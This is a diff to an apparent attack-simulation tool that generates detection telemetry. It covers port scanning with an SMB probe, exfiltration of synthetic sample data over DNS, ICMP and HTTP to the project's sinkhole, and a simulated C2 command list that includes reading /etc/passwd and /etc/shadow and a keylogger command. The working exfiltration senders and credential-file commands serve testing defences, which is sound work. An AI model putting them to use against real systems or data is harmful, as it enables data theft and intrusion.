@@ -10,21 +10,21 @@
 
 use crate::config::TechniqueConfig;
 use crate::techniques::{
-    AttackTechnique, CleanupFuture, ExecuteFuture, SimulationResult, Technique, TechniqueParameter,
+    AttackTechnique, CleanupFuture, ExecuteFuture, Matrix, SimulationResult, Technique, TechniqueParameter,
 };
 use async_trait::async_trait;
 
 use base64::{engine::general_purpose::STANDARD as BASE64, Engine as _};
 use futures::stream::{self, StreamExt};
-use log::{debug, error, info, warn};
-use std::fs::File;
+use log::{debug, info, warn};
 use std::io::Write;
-use std::path::Path;
 use std::sync::Arc;
 use std::time::Instant;
 use tokio::io::{AsyncReadExt, AsyncWriteExt};
 use tokio::net::{TcpStream, UdpSocket};
-use tokio::process::Command;
+use crate::runner::interrupt::interrupted;
+use crate::utils::bounded::Command;
+use crate::utils::run_files::{head, param, remove_artifacts, RunFiles};
 use tokio::sync::Semaphore;
 use tokio::time::{sleep, timeout, Duration};
 
@@ -47,6 +47,20 @@ pub const TARGETED_HIGH_VALUE_PORTS: &[u16] = &[
     502, 47808, 5040, // General services
     2049,
 ];
+
+/// The ports of `ports` a scan of `host` tries: all of them, but never port
+/// 22 of the sinkhole, which is its host's own SSH server.  `sinkhole_ip` is
+/// the address the scan goes to by default.
+async fn ports_to_scan(host: &str, ports: &[u16], sinkhole_ip: &str) -> Vec<u16> {
+    let spare = ports.contains(&22)
+        && (host == sinkhole_ip || crate::techniques::is_the_sinkhole(host).await);
+    ports.iter().copied().filter(|p| !(spare && *p == 22)).collect()
+}
+
+const PORT_22_SPARED: &str = "Port    22 - NOT SCANNED: at the sinkhole it is the host's own SSH";
+
+/// For the dry runs of the scans.
+const PORT_22_NOTE: &str = "; port 22 of the sinkhole is left out, as it is the host's own SSH";
 
 // Helper function to get service name based on port number
 fn get_service_name(port: u16) -> &'static str {
@@ -149,14 +163,53 @@ async fn grab_banner(stream: &mut TcpStream, port: u16) -> Option<String> {
         5432 => Some(b"\x00\x00\x00\x08\x04\xd2\x16\x2f".to_vec()),
         6379 => Some(b"PING\r\n".to_vec()),
         27017 => Some(b"\x3a\x00\x00\x00\x01\x00\x00\x00".to_vec()),
+        // SMB never speaks first, so without a probe this port always
+        // returns no banner. Real minimal SMB2 Negotiate Protocol Request
+        // (NetBIOS session header + SMB2 header + Negotiate body offering
+        // dialects 2.0.2 and 2.1) -- the same probe nmap's smb-protocols
+        // script sends.
+        445 => Some(vec![
+            // NetBIOS Session Service header: session message, length=104
+            0x00, 0x00, 0x00, 0x68,
+            // SMB2 header (64 bytes)
+            0xFE, 0x53, 0x4D, 0x42, // ProtocolId "\xfeSMB"
+            0x40, 0x00, // StructureSize = 64
+            0x00, 0x00, // CreditCharge
+            0x00, 0x00, 0x00, 0x00, // ChannelSequence + Reserved
+            0x00, 0x00, // Command = SMB2 NEGOTIATE (0)
+            0x01, 0x00, // CreditRequest = 1
+            0x00, 0x00, 0x00, 0x00, // Flags
+            0x00, 0x00, 0x00, 0x00, // NextCommand
+            0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // MessageId = 0
+            0x00, 0x00, 0x00, 0x00, // Reserved (ProcessId)
+            0x00, 0x00, 0x00, 0x00, // TreeId
+            0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // SessionId
+            0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // Signature (16 bytes)
+            0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+            // Negotiate Request body (40 bytes)
+            0x24, 0x00, // StructureSize = 36
+            0x02, 0x00, // DialectCount = 2
+            0x01, 0x00, // SecurityMode = signing enabled
+            0x00, 0x00, // Reserved
+            0x00, 0x00, 0x00, 0x00, // Capabilities
+            0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // ClientGuid (16 bytes)
+            0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+            0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // ClientStartTime
+            0x02, 0x02, // Dialect: SMB 2.0.2
+            0x10, 0x02, // Dialect: SMB 2.1
+        ]),
         _ => None,
     };
 
     // Send greeting if needed
     if let Some(msg) = greeting {
-        if let Err(e) = stream.write_all(&msg).await {
-            warn!("Failed to send greeting to port {port}: {e}");
-            return None;
+        match timeout(Duration::from_secs(2), stream.write_all(&msg)).await {
+            Ok(Ok(())) => {}
+            Ok(Err(e)) => {
+                warn!("Failed to send greeting to port {port}: {e}");
+                return None;
+            }
+            Err(_) => return None,
         }
     }
 
@@ -272,6 +325,7 @@ impl AttackTechnique for NetworkServiceDiscovery {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -315,11 +369,8 @@ impl AttackTechnique for NetworkServiceDiscovery {
                 .unwrap_or(&"true".to_string())
                 .to_lowercase()
                 == "true";
-            let output_file = config
-                .parameters
-                .get("output_file")
-                .unwrap_or(&"/tmp/signalbench_port_scan_results.txt".to_string())
-                .clone();
+            const DEFAULT_OUTPUT: &str = "/tmp/signalbench_port_scan_results.txt";
+            let requested_output = param(config, "output_file");
 
             if dry_run {
                 let udp_msg = if enable_udp { " with UDP scanning" } else { "" };
@@ -331,8 +382,8 @@ impl AttackTechnique for NetworkServiceDiscovery {
                 return Ok(SimulationResult {
                     technique_id: technique_info.id,
                     success: true,
-                    message: format!("Would perform comprehensive TCP{udp_msg} port scanning on {target_hosts} (resolved sinkhole.signalbench.sigre.xyz, fallback 198.135.184.22) for ports {ports}{targeted_msg}; on fallback, traffic is unidirectional (send-only)"),
-                    artifacts: vec![output_file],
+                    message: format!("Would perform comprehensive TCP{udp_msg} port scanning on {target_hosts} (resolved sinkhole.signalbench.sigre.xyz, fallback 198.135.184.22) for ports {ports}{targeted_msg}; on fallback, traffic is unidirectional (send-only){PORT_22_NOTE}"),
+                    artifacts: vec![requested_output.unwrap_or_else(|| DEFAULT_OUTPUT.to_string())],
                     cleanup_required: true,
                 });
             }
@@ -371,9 +422,9 @@ impl AttackTechnique for NetworkServiceDiscovery {
                 vec![]
             };
 
-            // Create output file
-            let mut file = File::create(&output_file)
-                .map_err(|e| format!("Failed to create output file: {e}"))?;
+            // Create output file (owner-only, new)
+            let mut run = RunFiles::new();
+            let (output_file, mut file) = run.log(requested_output.as_deref(), DEFAULT_OUTPUT)?;
 
             writeln!(
                 file,
@@ -422,9 +473,16 @@ impl AttackTechnique for NetworkServiceDiscovery {
             // Perform real TCP scanning on all targets
             for host in &hosts {
                 writeln!(file, "\n[*] Scanning host: {host}").unwrap();
-                writeln!(file, "[*] {} ports to scan", port_list.len()).unwrap();
+                let scanned = ports_to_scan(host, &port_list, &sinkhole_ip).await;
+                if scanned.len() < port_list.len() {
+                    writeln!(file, "{PORT_22_SPARED}").unwrap();
+                }
+                writeln!(file, "[*] {} ports to scan", scanned.len()).unwrap();
 
-                for port in &port_list {
+                for port in &scanned {
+                    if interrupted() {
+                        break;
+                    }
                     total_ports_scanned += 1;
                     let addr = format!("{host}:{port}");
 
@@ -546,8 +604,11 @@ impl AttackTechnique for NetworkServiceDiscovery {
                 for host in &hosts {
                     writeln!(file, "\n[*] Targeted scan on host: {host}").unwrap();
 
-                    for port in TARGETED_HIGH_VALUE_PORTS {
+                    for port in &ports_to_scan(host, TARGETED_HIGH_VALUE_PORTS, &sinkhole_ip).await {
                         // Skip if already scanned in sequential phase
+                        if interrupted() {
+                            break;
+                        }
                         if port_list.contains(port) {
                             debug!("[T1046-TARGETED] Skipping port {port} (already scanned in Phase 1)");
                             continue;
@@ -699,32 +760,14 @@ impl AttackTechnique for NetworkServiceDiscovery {
                 technique_id: technique_info.id,
                 success: true,
                 message: summary,
-                artifacts: vec![output_file.to_string()],
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    // Check if it's a directory
-                    if Path::new(artifact).is_dir() {
-                        if let Err(e) = std::fs::remove_dir_all(artifact) {
-                            error!("Failed to remove directory {artifact}: {e}");
-                        } else {
-                            debug!("Removed directory: {artifact}");
-                        }
-                    } else if let Err(e) = std::fs::remove_file(artifact) {
-                        error!("Failed to remove artifact {artifact}: {e}");
-                    } else {
-                        debug!("Removed artifact: {artifact}");
-                    }
-                }
-            }
-            Ok(())
-        })
+        Box::pin(async move { remove_artifacts(artifacts) })
     }
 }
 
@@ -742,6 +785,230 @@ const T1048_DNS_CHUNK_ESTIMATE: usize = 62;
 /// Honours /etc/hosts and /etc/resolv.conf identically to getaddrinfo(3).
 /// Falls back to T1048_SAFE_TEST_IP_FALLBACK on any error so DNS is never
 /// a hard dependency for technique execution.
+/// A DNS query packet (RD set, one question, class IN) for `qname`; None
+/// when a label is empty or longer than 63 bytes or the name exceeds 253.
+pub fn build_dns_query(txid: u16, qname: &str, qtype: u16) -> Option<Vec<u8>> {
+    let name = qname.trim_end_matches('.');
+    if name.is_empty() || name.len() > 253 {
+        return None;
+    }
+    let mut pkt = Vec::with_capacity(32 + name.len());
+    pkt.extend_from_slice(&txid.to_be_bytes());
+    pkt.extend_from_slice(&[0x01, 0x00, 0x00, 0x01, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00]);
+    for label in name.split('.') {
+        if label.is_empty() || label.len() > 63 {
+            return None;
+        }
+        pkt.push(label.len() as u8);
+        pkt.extend_from_slice(label.as_bytes());
+    }
+    pkt.push(0);
+    pkt.extend_from_slice(&qtype.to_be_bytes());
+    pkt.extend_from_slice(&[0x00, 0x01]);
+    Some(pkt)
+}
+
+/// The T1048 exfil label for one chunk: URL-safe base64 without padding
+/// (valid DNS label bytes), lowercased and cut to 30 characters as before.
+pub fn t1048_dns_label(chunk: &str) -> String {
+    use base64::engine::general_purpose::URL_SAFE_NO_PAD;
+    let encoded = URL_SAFE_NO_PAD.encode(chunk).to_lowercase();
+    encoded.chars().take(30).collect()
+}
+
+/// One T1048 DNS exfil query sent natively (val110 PE-01/net-02: it shelled
+/// out to dig, so a host without dig sent nothing and reported success).
+#[derive(Debug)]
+pub struct DnsExfilQuery {
+    pub qname: String,
+    /// Ok(true) answered, Ok(false) sent but unanswered, Err(send error)
+    pub outcome: Result<bool, String>,
+}
+
+/// Send one A query per chunk to `server` over UDP, waiting up to
+/// `reply_wait` for each answer.
+pub async fn send_dns_exfil_queries(
+    chunks: &[&str],
+    zone: &str,
+    server: std::net::SocketAddr,
+    reply_wait: Duration,
+    pace: Duration,
+) -> Vec<DnsExfilQuery> {
+    let bind = if server.is_ipv4() { "0.0.0.0:0" } else { "[::]:0" };
+    let sock = match UdpSocket::bind(bind).await {
+        Ok(s) => s,
+        Err(e) => {
+            return chunks
+                .iter()
+                .map(|c| DnsExfilQuery {
+                    qname: format!("{}.{zone}", t1048_dns_label(c)),
+                    outcome: Err(format!("UDP socket: {e}")),
+                })
+                .collect()
+        }
+    };
+    let mut out = Vec::with_capacity(chunks.len());
+    for (i, chunk) in chunks.iter().enumerate() {
+        let qname = format!("{}.{zone}", t1048_dns_label(chunk));
+        let txid = rand::random::<u16>();
+        let outcome = match build_dns_query(txid, &qname, 1) {
+            None => Err("query name is not a valid DNS name".to_string()),
+            Some(pkt) => match sock.send_to(&pkt, server).await {
+                Err(e) => Err(e.to_string()),
+                Ok(_) => {
+                    let mut buf = [0u8; 512];
+                    let answered = matches!(
+                        timeout(reply_wait, sock.recv_from(&mut buf)).await,
+                        Ok(Ok((n, _))) if n >= 2 && buf[..2] == txid.to_be_bytes()
+                    );
+                    Ok(answered)
+                }
+            },
+        };
+        out.push(DnsExfilQuery { qname, outcome });
+        if i + 1 < chunks.len() {
+            sleep(pace).await;
+        }
+    }
+    out
+}
+
+/// T1048's status for a protocol run that sent `sent` of `total`.
+pub fn exfil_outcome(protocol: &str, sent: usize, total: usize, last_error: Option<&str>) -> (bool, Option<String>) {
+    if total > 0 && sent == 0 {
+        (
+            false,
+            Some(format!(
+                "Exfiltration over {protocol} sent 0 of {total} chunks: {}",
+                last_error.unwrap_or("nothing could be sent")
+            )),
+        )
+    } else if sent < total {
+        (true, Some(format!("[PARTIAL] Exfiltration over {protocol} sent {sent} of {total} chunks")))
+    } else {
+        (true, None)
+    }
+}
+
+/// Whether ping sent its packet: it says so in its statistics, whatever came
+/// back (it exits 1 for a packet nobody answered, and BusyBox's also for a
+/// host it could not find).  Else why not.
+fn ping_sent(result: &std::io::Result<std::process::Output>) -> Result<(), String> {
+    let output = match result {
+        Ok(output) => output,
+        Err(e) => return Err(format!("ping: {e}")),
+    };
+    if output.status.success() || String::from_utf8_lossy(&output.stdout).contains("1 packets transmitted") {
+        return Ok(());
+    }
+    let stderr = String::from_utf8_lossy(&output.stderr);
+    let why = stderr.lines().map(str::trim).find(|l| !l.is_empty()).unwrap_or("no packet sent");
+    Err(format!("ping exit {}: {}", output.status.code().unwrap_or(-1), head(why, 120)))
+}
+
+/// A `protocol` parameter with a mode to run, in lower case; an unknown one
+/// is an error before anything is made (it was a success that sent nothing).
+fn known_protocol(protocol: &str, modes: [&str; 3]) -> Result<String, String> {
+    let protocol = protocol.trim().to_lowercase();
+    if modes.contains(&protocol.as_str()) {
+        Ok(protocol)
+    } else {
+        Err(format!("Unsupported protocol '{protocol}' (supported: {})", modes.join(", ")))
+    }
+}
+
+/// Send each payload over its own TCP connection (val110 net-01: the nc
+/// command got `<` and the file name as literal arguments, so not one byte
+/// was ever sent, and every spawn counted as a transmission).  Returns per
+/// payload Ok(bytes written plus any response) or Err(reason).
+pub async fn send_tcp_payloads(
+    target: &str,
+    port: &str,
+    payloads: &[String],
+    connect_wait: Duration,
+    read_wait: Option<Duration>,
+) -> Vec<Result<(usize, Vec<u8>), String>> {
+    let mut out = Vec::with_capacity(payloads.len());
+    for payload in payloads {
+        let addr = format!("{target}:{port}");
+        let r = match timeout(connect_wait, TcpStream::connect(&addr)).await {
+            Err(_) => Err(format!("connect to {addr} timed out")),
+            Ok(Err(e)) => Err(format!("connect to {addr}: {e}")),
+            Ok(Ok(mut stream)) => match stream.write_all(payload.as_bytes()).await {
+                Err(e) => Err(format!("write: {e}")),
+                Ok(()) => {
+                    let _ = stream.shutdown().await;
+                    let mut resp = Vec::new();
+                    if let Some(w) = read_wait {
+                        let mut buf = [0u8; 2048];
+                        if let Ok(Ok(n)) = timeout(w, stream.read(&mut buf)).await {
+                            resp.extend_from_slice(&buf[..n]);
+                        }
+                    }
+                    Ok((payload.len(), resp))
+                }
+            },
+        };
+        out.push(r);
+    }
+    out
+}
+
+/// Send each payload as one UDP datagram from a fresh socket (val110 9.3:
+/// the UDP mode piped a temp file through nc, so with no nc nothing left,
+/// and every spawn counted as a transmission).  Returns per payload
+/// Ok(bytes the kernel took, any reply within `read_wait`) or Err(reason):
+/// only a datagram handed whole to the kernel counts as sent.
+pub async fn send_udp_payloads(
+    target: &str,
+    port: &str,
+    payloads: &[String],
+    read_wait: Option<Duration>,
+) -> Vec<Result<(usize, Vec<u8>), String>> {
+    let addr = match port.parse::<u16>() {
+        Err(_) => Err(format!("bad UDP port {port:?}")),
+        Ok(p) => match tokio::net::lookup_host((target, p)).await {
+            Err(e) => Err(format!("resolve {target}: {e}")),
+            Ok(mut addrs) => addrs
+                .next()
+                .ok_or_else(|| format!("resolve {target}: no address")),
+        },
+    };
+    let mut out = Vec::with_capacity(payloads.len());
+    for payload in payloads {
+        let r = match &addr {
+            Err(e) => Err(e.clone()),
+            Ok(addr) => {
+                let bind = if addr.is_ipv4() { "0.0.0.0:0" } else { "[::]:0" };
+                match UdpSocket::bind(bind).await {
+                    Err(e) => Err(format!("UDP socket: {e}")),
+                    Ok(sock) => match sock.connect(addr).await {
+                        Err(e) => Err(format!("UDP connect {addr}: {e}")),
+                        Ok(()) => match sock.send(payload.as_bytes()).await {
+                            Err(e) => Err(format!("send to {addr}: {e}")),
+                            Ok(n) if n != payload.len() => {
+                                Err(format!("send to {addr}: {n} of {} bytes", payload.len()))
+                            }
+                            Ok(n) => {
+                                let mut resp = Vec::new();
+                                if let Some(w) = read_wait {
+                                    let mut buf = [0u8; 2048];
+                                    if let Ok(Ok(got)) = timeout(w, sock.recv(&mut buf)).await {
+                                        resp.extend_from_slice(&buf[..got]);
+                                    }
+                                }
+                                Ok((n, resp))
+                            }
+                        },
+                    },
+                }
+            }
+        };
+        out.push(r);
+    }
+    out
+}
+
 async fn resolve_sinkhole_ip_t1048() -> String {
     use tokio::net::lookup_host;
     match lookup_host(format!("{}:80", T1048_SINKHOLE_LOOKUP_DOMAIN)).await {
@@ -811,6 +1078,7 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -824,24 +1092,24 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
                 .get("protocol")
                 .unwrap_or(&"dns".to_string())
                 .clone();
-            let data_file = config
-                .parameters
-                .get("data_file")
-                .unwrap_or(&"/tmp/signalbench_exfil_data.txt".to_string())
-                .clone();
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_exfil_log.txt".to_string())
-                .clone();
+            let mode = known_protocol(&protocol, ["dns", "icmp", "http"])?;
+            const DEFAULT_DATA: &str = "/tmp/signalbench_exfil_data.txt";
+            const DEFAULT_LOG: &str = "/tmp/signalbench_exfil_log.txt";
+            let requested_data = param(config, "data_file");
+            let requested_log = param(config, "log_file");
             let target = config
                 .parameters
                 .get("target")
                 .unwrap_or(&"t1048.signalbench.sigre.xyz".to_string())
                 .clone();
+            if mode == "http" {
+                crate::techniques::refuse_sinkhole_ssh_url(&target).await?;
+            }
 
             if dry_run {
-                let dry_msg = if protocol.to_lowercase() == "dns" {
+                let data_file = requested_data.unwrap_or_else(|| DEFAULT_DATA.to_string());
+                let log_file = requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string());
+                let dry_msg = if mode == "dns" {
                     let sinkhole_ip = resolve_sinkhole_ip_t1048().await;
                     format!(
                         "Would exfiltrate via DNS: ~{} queries routed directly to {} (@{}) for target domain {}",
@@ -861,9 +1129,11 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
                 });
             }
 
-            // Create sample data file
-            let mut file =
-                File::create(&data_file).map_err(|e| format!("Failed to create data file: {e}"))?;
+            // Create sample data file: new and owner-only, in a private
+            // directory unless a path is named (never one that exists)
+            let mut run = RunFiles::new();
+            let data_file = run.place(requested_data.as_deref(), DEFAULT_DATA)?;
+            let mut file = run.create(&data_file)?;
 
             // Create test sensitive data for exfiltration telemetry
             writeln!(file, "CONFIDENTIAL - Internal Use Only").unwrap();
@@ -895,8 +1165,7 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
             drop(file);
 
             // Create log file
-            let mut log_file_handle =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            let (log_file, mut log_file_handle) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             // Write header
             writeln!(
@@ -916,7 +1185,8 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
             .unwrap();
 
             // Simulate exfiltration process based on the selected protocol
-            match protocol.to_lowercase().as_str() {
+            // (sent, total, last error), counting only real sends
+            let (sent, total, last_error): (usize, usize, Option<String>) = match mode.as_str() {
                 "dns" => {
                     writeln!(
                         log_file_handle,
@@ -926,7 +1196,7 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
 
                     // Resolve sinkhole IP once; every query is routed directly to
                     // the EC2 authoritative server via @<sinkhole_ip> so DNS packets
-                    // cross the PA-440 regardless of the host recursive resolver.
+                    // cross the firewall regardless of the host recursive resolver.
                     let sinkhole_ip = resolve_sinkhole_ip_t1048().await;
                     info!(
                         "[T1048] DNS exfil: routing queries directly to {} (@{})",
@@ -944,80 +1214,60 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
 
                     writeln!(
                         log_file_handle,
-                        "Encoding data into Base64 before exfiltration..."
+                        "Encoding data into URL-safe Base64 labels before exfiltration..."
                     )
                     .unwrap();
+
+                    // Native UDP queries straight to the sinkhole (no dig needed)
+                    let server: std::net::SocketAddr = match format!("{sinkhole_ip}:53").parse() {
+                        Ok(a) => a,
+                        Err(e) => return Err(format!("[T1048] bad sinkhole address {sinkhole_ip}: {e}")),
+                    };
+                    let results = send_dns_exfil_queries(
+                        &chunks,
+                        &target,
+                        server,
+                        Duration::from_millis(1500),
+                        Duration::from_millis(100),
+                    )
+                    .await;
                     let mut successful_exfils = 0usize;
                     let mut queries_resolved = 0usize;
-
-                    for (i, chunk) in chunks.iter().enumerate() {
-                        // Base64 encode the data
-                        let encoded = BASE64.encode(chunk);
-                        // Truncate encoded data to reasonable size for DNS
-                        let encoded = &encoded[0..std::cmp::min(encoded.len(), 30)];
-
-                        // Create the DNS query
-                        let subdomain = encoded.to_lowercase().to_string();
-                        let query = format!("{subdomain}.{target}");
-
-                        debug!("[T1048] DNS query {}/{}: {}", i + 1, total, query);
+                    let mut last_error: Option<String> = None;
+                    for (i, (chunk, q)) in chunks.iter().zip(&results).enumerate() {
+                        debug!("[T1048] DNS query {}/{}: {}", i + 1, total, q.qname);
                         writeln!(
                             log_file_handle,
                             "[{}] Exfiltrating chunk: {} -> DNS query: {}",
                             i + 1,
                             chunk,
-                            query
+                            q.qname
                         )
                         .unwrap();
-
-                        // Route directly to EC2 sinkhole, bypassing split-horizon resolvers.
-                        let output = Command::new("dig")
-                            .arg(format!("@{sinkhole_ip}"))
-                            .arg(&query)
-                            .arg("+short")
-                            .output()
-                            .await;
-
-                        match output {
-                            Ok(result) => {
-                                let status = result.status.code().unwrap_or(-1);
-                                let stdout = String::from_utf8_lossy(&result.stdout);
-                                let stderr = String::from_utf8_lossy(&result.stderr);
-
-                                debug!(
-                                    "[T1048] dig status={} response={}",
-                                    status,
-                                    stdout.trim()
-                                );
-                                writeln!(log_file_handle, "    Status: {status}").unwrap();
-                                if !stdout.is_empty() {
-                                    writeln!(log_file_handle, "    Response: {stdout}").unwrap();
-                                }
-                                if !stderr.is_empty() {
-                                    writeln!(log_file_handle, "    Error: {stderr}").unwrap();
-                                }
-
+                        match &q.outcome {
+                            Ok(answered) => {
                                 successful_exfils += 1;
-                                if status == 0 {
+                                if *answered {
                                     queries_resolved += 1;
                                 }
+                                writeln!(
+                                    log_file_handle,
+                                    "    Sent to {server} ({})",
+                                    if *answered { "answered" } else { "no answer" }
+                                )
+                                .unwrap();
                             }
                             Err(e) => {
-                                writeln!(log_file_handle, "    Failed to execute DNS query: {e}")
+                                last_error = Some(e.clone());
+                                writeln!(log_file_handle, "    Failed to send DNS query: {e}")
                                     .unwrap();
                             }
                         }
-
-                        // Add delay between requests to avoid flooding
-                        sleep(Duration::from_millis(100)).await;
                     }
 
                     info!(
-                        "[T1048] DNS exfil: {} queries sent to {}, {} resolved, {} failed",
-                        total,
-                        sinkhole_ip,
-                        queries_resolved,
-                        total.saturating_sub(queries_resolved)
+                        "[T1048] DNS exfil: {} of {} queries sent to {}, {} answered",
+                        successful_exfils, total, sinkhole_ip, queries_resolved
                     );
                     writeln!(
                         log_file_handle,
@@ -1026,6 +1276,7 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
                         total
                     )
                     .unwrap();
+                    (successful_exfils, total, last_error)
                 }
                 "icmp" => {
                     writeln!(
@@ -1042,7 +1293,8 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
                     let chunks: Vec<&str> = data.lines().collect();
 
                     writeln!(log_file_handle, "Preparing data for ICMP exfiltration...").unwrap();
-                    let mut successful_exfils = 0;
+                    let mut successful_exfils = 0usize;
+                    let mut last_error: Option<String> = None;
 
                     for (i, chunk) in chunks.iter().enumerate() {
                         // Encode data in hex for ICMP payload
@@ -1067,6 +1319,10 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
                             .output()
                             .await;
 
+                        match ping_sent(&output) {
+                            Ok(()) => successful_exfils += 1,
+                            Err(e) => last_error = Some(e),
+                        }
                         match output {
                             Ok(result) => {
                                 let status = result.status.code().unwrap_or(-1);
@@ -1074,16 +1330,9 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
                                 let stderr = String::from_utf8_lossy(&result.stderr);
 
                                 writeln!(log_file_handle, "    Status: {status}").unwrap();
-                                if status == 0 {
-                                    successful_exfils += 1;
-                                }
 
                                 if !stdout.is_empty() {
-                                    let summary = if stdout.len() > 200 {
-                                        format!("{}... (truncated)", &stdout[0..200])
-                                    } else {
-                                        stdout.to_string()
-                                    };
+                                    let summary = head(&stdout, 200);
                                     writeln!(log_file_handle, "    Response: {summary}").unwrap();
                                 }
 
@@ -1103,6 +1352,7 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
 
                     writeln!(log_file_handle, "\nExfiltration complete - {}/{} chunks of data sent via actual ICMP packets", 
                         successful_exfils, chunks.len()).unwrap();
+                    (successful_exfils, chunks.len(), last_error)
                 }
                 "http" => {
                     writeln!(
@@ -1119,7 +1369,8 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
                     let chunks: Vec<&str> = data.lines().collect();
 
                     writeln!(log_file_handle, "Preparing data for HTTP exfiltration...").unwrap();
-                    let mut successful_exfils = 0;
+                    let mut successful_exfils = 0usize;
+                    let mut last_error: Option<String> = None;
 
                     for (i, chunk) in chunks.iter().enumerate() {
                         // Encode data for HTTP request
@@ -1147,14 +1398,12 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
                                 writeln!(log_file_handle, "    Status: {status}").unwrap();
                                 if status == 0 {
                                     successful_exfils += 1;
+                                } else {
+                                    last_error = Some(format!("curl exit {status}"));
                                 }
 
                                 if !stdout.is_empty() {
-                                    let summary = if stdout.len() > 200 {
-                                        format!("{}... (truncated)", &stdout[0..200])
-                                    } else {
-                                        stdout.to_string()
-                                    };
+                                    let summary = head(&stdout, 200);
                                     writeln!(log_file_handle, "    Response: {summary}").unwrap();
                                 }
 
@@ -1168,6 +1417,7 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
                                     "    Failed to execute HTTP request: {e}"
                                 )
                                 .unwrap();
+                                last_error = Some(format!("curl: {e}"));
                             }
                         }
 
@@ -1177,58 +1427,73 @@ impl AttackTechnique for ExfiltrationOverAlternativeProtocol {
 
                     writeln!(log_file_handle, "\nExfiltration complete - {}/{} chunks of data sent via actual HTTP requests", 
                         successful_exfils, chunks.len()).unwrap();
+                    (successful_exfils, chunks.len(), last_error)
                 }
-                _ => {
-                    writeln!(
-                        log_file_handle,
-                        "\n## ERROR: Unsupported protocol '{protocol}'"
-                    )
-                    .unwrap();
-                    writeln!(log_file_handle, "Supported protocols: dns, icmp, http").unwrap();
-                }
-            }
+                other => return Err(format!("Unsupported protocol '{other}'")),
+            };
 
             // Close log file
             drop(log_file_handle);
 
             info!("Exfiltration simulation complete, logs saved to {log_file}");
 
+            let (success, status_message) =
+                exfil_outcome(&protocol, sent, total, last_error.as_deref());
             Ok(SimulationResult {
                 technique_id: technique_info.id,
-                success: true,
-                message: format!("Exfiltration over {protocol} simulation completed. Data file: {data_file}, Logs: {log_file}"),
-                artifacts: vec![data_file.to_string(), log_file.to_string()],
+                success,
+                message: match status_message {
+                    Some(m) => format!("{m}. Data file: {data_file}, Logs: {log_file}"),
+                    None => format!("Exfiltration over {protocol} simulation completed. Data file: {data_file}, Logs: {log_file}"),
+                },
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
     }
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
-        Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    // Check if it's a directory
-                    if Path::new(artifact).is_dir() {
-                        if let Err(e) = std::fs::remove_dir_all(artifact) {
-                            error!("Failed to remove directory {artifact}: {e}");
-                        } else {
-                            debug!("Removed directory: {artifact}");
-                        }
-                    } else if let Err(e) = std::fs::remove_file(artifact) {
-                        error!("Failed to remove artifact {artifact}: {e}");
-                    } else {
-                        debug!("Removed artifact: {artifact}");
-                    }
-                }
-            }
-            Ok(())
-        })
+        Box::pin(async move { remove_artifacts(artifacts) })
     }
 }
 
 // ======================================
 // T1095 - Non-Application Layer Protocol
 // ======================================
+
+/// The C2 commands sent, and run locally for a realistic response.
+fn t1095_commands() -> Vec<&'static str> {
+    vec![
+        "whoami",
+        "hostname",
+        "ip addr",
+        "cat /etc/passwd",
+        "ps aux",
+        "ls -la /root",
+        // -xdev: stay on the root filesystem (val110 net-06: the walk
+        // automounted tracefs under /sys/kernel/debug, and on a server it
+        // would descend into NFS and other network mounts)
+        "find / -xdev -perm -4000 -type f",
+        "download /etc/shadow",
+        "keylog start",
+        "screenshot",
+    ]
+}
+
+/// Run one C2 command locally, at most 30 s; the start of what it printed.
+async fn t1095_run_locally(cmd: &str) -> Option<String> {
+    match Command::new("sh").arg("-c").arg(cmd).limit(Duration::from_secs(30)).output().await {
+        Ok(out) => {
+            let stdout = String::from_utf8_lossy(&out.stdout);
+            (!stdout.is_empty()).then(|| head(&stdout, 200))
+        }
+        Err(e) => {
+            debug!("[T1095] Local execution of '{cmd}': {e}");
+            None
+        }
+    }
+}
+
 pub struct NonApplicationLayerProtocol {}
 
 #[async_trait]
@@ -1276,6 +1541,7 @@ impl AttackTechnique for NonApplicationLayerProtocol {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
